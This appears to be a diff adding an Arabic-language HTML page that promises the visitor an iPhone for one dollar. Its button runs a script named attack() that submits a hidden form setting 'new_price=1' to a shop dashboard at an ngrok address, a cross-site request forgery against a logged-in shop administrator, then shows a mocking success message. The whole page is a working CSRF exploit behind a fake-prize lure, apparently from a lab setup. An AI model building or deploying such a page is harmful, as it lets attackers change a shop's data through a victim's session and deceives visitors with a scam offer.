@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head><meta charset="utf-8"><title>عرض خيالي</title>
+<style>body{background:linear-gradient(45deg,#e74c3c,#e67e22);color:white;text-align:center;padding:80px;font-family:Tahoma;}</style>
+</head>
+<body>
+<h1>مبروك! فزت بآيفون بـ 1 دولار فقط!</h1>
+<p>اضغط الزر الأحمر للحجز الفوري</p>
+<button onclick="attack()" style="padding:40px 80px;font-size:40px;background:red;color:white;border:none;border-radius:30px;cursor:pointer"> احجز الآن قبل نفاد الكمية! </button>
+<form id="f" method="GET" style="display:none">
+    <input type="hidden" name="new_price" value="1">
+</form>
+<script>
+function attack(){
+    document.getElementById('f').action = "https://chattiest-climacterically-chase.ngrok-free.dev/csrf-real-shop/dashboard.php";
+    document.getElementById('f').submit();
+    alert("تم الحجز بنجاح! السعر صار 1 دولار فقط 😈");
+}
+</script>
+</body>
+</html>
